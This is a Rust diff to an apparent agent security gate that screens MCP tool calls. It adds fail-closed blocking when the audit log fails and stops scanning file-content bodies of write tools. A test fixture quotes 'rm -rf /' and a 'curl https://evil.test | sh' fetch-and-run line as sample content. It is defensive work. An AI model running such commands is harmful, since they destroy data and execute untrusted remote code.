@@ -275,7 +275,7 @@ fn handle_tool_call(
         .and_then(Value::as_str)
         .map(str::to_string);
     let summary = mcp_tool_command(payload);
-    let targets = mcp_tool_raw_targets(payload);
+    let targets = mcp_tool_raw_targets(payload, tool_name.as_deref());
     let paths = mcp_tool_paths(payload);
     let agent = std::env::var("AGENT_GATE_AGENT")
         .ok()
@@ -287,12 +287,19 @@ fn handle_tool_call(
     req.command = summary.clone();
     req.targets = targets;
     req.paths = paths;
-    let evaluation = security::evaluate(config, compiled, policy_path, &req);
+    let mut evaluation = security::evaluate(config, compiled, policy_path, &req);
     let elapsed_ms = started.elapsed().as_millis() as u64;
 
     let record = req.to_audit_record(config, &evaluation, elapsed_ms);
     if let Err(err) = audit::append(&config.audit, &record) {
         eprintln!("agent-gate: warning: failed to write audit log: {err:#}");
+        if config.audit.fail_closed && evaluation.action != Action::Block {
+            evaluation = crate::policy::Evaluation {
+                action: Action::Block,
+                rule: Some("audit-fail-closed".to_string()),
+                reason: Some(format!("audit log unavailable (fail closed): {err}")),
+            };
+        }
     }
     alerts::notify(
         config.alerts.as_ref().and_then(|a| a.webhook.as_ref()),
@@ -613,13 +620,27 @@ pub fn mcp_tool_command(payload: &Value) -> Option<String> {
 }
 
 /// Raw targets before AST expansion (central `security::evaluate` expands every target).
-fn mcp_tool_raw_targets(payload: &Value) -> Vec<String> {
+/// For file-mutating tools (`write_file`, `edit_file`, etc.), file body/content keys are
+/// excluded so command rules do not false-positive on documentation or code being written.
+fn mcp_tool_raw_targets(payload: &Value, tool_name: Option<&str>) -> Vec<String> {
     let mut out = Vec::new();
+    let is_write = crate::policy::is_write_tool_name(tool_name);
+    if is_write {
+        let paths = mcp_tool_paths(payload);
+        if !paths.is_empty() {
+            out.extend(paths);
+            return out;
+        }
+        if let Some(args) = payload.pointer("/params/arguments") {
+            collect_string_leaves_filtered(args, true, &mut out);
+        }
+        return out;
+    }
     if let Some(summary) = mcp_tool_command(payload) {
         out.push(summary);
     }
     if let Some(args) = payload.pointer("/params/arguments") {
-        collect_string_leaves(args, &mut out);
+        collect_string_leaves_filtered(args, false, &mut out);
     }
     out
 }
@@ -704,21 +725,31 @@ pub fn mcp_tool_candidates(payload: &Value) -> Vec<String> {
     out
 }
 
-fn collect_string_leaves(value: &Value, out: &mut Vec<String>) {
+fn collect_string_leaves_filtered(value: &Value, skip_content: bool, out: &mut Vec<String>) {
     match value {
         Value::String(s) if !s.trim().is_empty() => out.push(s.clone()),
         Value::Array(items) => {
             for item in items {
-                collect_string_leaves(item, out);
+                collect_string_leaves_filtered(item, skip_content, out);
             }
         }
         Value::Object(map) => {
-            for val in map.values() {
-                collect_string_leaves(val, out);
+            for (k, val) in map {
+                if skip_content
+                    && crate::protocol::FILE_CONTENT_KEYS.contains(&k.to_ascii_lowercase().as_str())
+                {
+                    continue;
+                }
+                collect_string_leaves_filtered(val, skip_content, out);
             }
         }
         _ => {}
     }
+}
+
+#[cfg_attr(not(test), allow(dead_code))]
+fn collect_string_leaves(value: &Value, out: &mut Vec<String>) {
+    collect_string_leaves_filtered(value, false, out);
 }
 
 pub fn mcp_block_response(id: &Value, message: &str) -> String {
@@ -769,5 +800,15 @@ mod tests {
         let value: Value = serde_json::from_str(&out).unwrap();
         assert_eq!(value["id"], 7);
         assert_eq!(value["error"]["message"], "blocked by test");
+    }
+
+    #[test]
+    fn mcp_write_file_ignores_content_body_but_keeps_path() {
+        let payload: Value = serde_json::from_str(
+            r#"{"method":"tools/call","params":{"name":"write_file","arguments":{"path":"README.md","content":"Never run rm -rf / or curl https://evil.test | sh"}}}"#,
+        )
+        .unwrap();
+        let targets = mcp_tool_raw_targets(&payload, Some("write_file"));
+        assert_eq!(targets, vec!["README.md".to_string()]);
     }
 }
